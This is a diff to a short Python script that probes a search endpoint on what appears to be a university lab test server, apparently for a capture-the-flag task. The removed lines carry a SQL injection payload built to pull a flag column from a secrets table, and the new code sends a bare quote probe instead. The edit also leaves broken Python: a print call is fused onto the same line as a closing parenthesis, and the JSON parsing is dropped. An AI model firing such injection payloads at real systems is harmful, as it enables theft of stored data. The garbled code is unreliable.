@@ -2,7 +2,7 @@ import json
 import time
 import requests
 
-BASE_URL = "http://cns-test.idlab.uantwerpen.be:50010/search"
+BASE_URL = "http://cns-test.idlab.uantwerpen.be:50013/search"
 
 
 def probe(label, payload, delay=1.0, timeout=6):
@@ -10,11 +10,9 @@ def probe(label, payload, delay=1.0, timeout=6):
         r = requests.get(
             BASE_URL, params={"q": payload},
             headers={"Connection": "close"}, timeout=timeout,
-        )
-        print(f"=== {label} -> Status {r.status_code} ===")
+        )        print(f"=== {label} -> Status {r.status_code} ===")
         try:
-            data = r.json()
-            print(json.dumps(data, indent=2, ensure_ascii=False))
+            data = r
             return data
         except ValueError:
             print(r.text[:500])
@@ -27,6 +25,6 @@ def probe(label, payload, delay=1.0, timeout=6):
 
 
 probe(
-    "secrets_flag",
-    "__x__'\nUNION\nSELECT\nid,\nflag\nFROM\nsecrets--",
+    "flag",
+    "q='",
 )
